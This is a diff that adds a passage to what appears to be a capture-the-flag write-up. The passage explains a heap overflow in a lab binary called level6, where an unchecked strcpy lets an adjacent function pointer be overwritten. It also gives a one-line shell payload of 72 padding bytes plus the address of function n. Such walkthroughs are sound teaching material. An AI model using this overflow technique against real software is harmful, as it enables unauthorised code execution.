@@ -67,3 +67,12 @@ void main(undefined4 param_1,int param_2)
 }
 ```
 
+The `ppcVar1` variable is malloc right after `__dest` variable, so we know that `ppcVar1` malloc chunk is right after the `__dest` chunk. We can overflow `__dest` buffer because `strcpy` doesn't have any boundary check. With this we can overwrite `ppcVar1` to address of function `n` so it will get called. 
+
+We also learned that the malloc chunk structure contains metadata that is 8 bytes before the actual payload address. So the total bytes we need to overflow is 64 + 8 = 72 bytes.
+
+With this we can build our payload
+```shell
+./level6 $(python -c 'print 72*"A" + "\x54\x84\x04\x08"')
+
+```
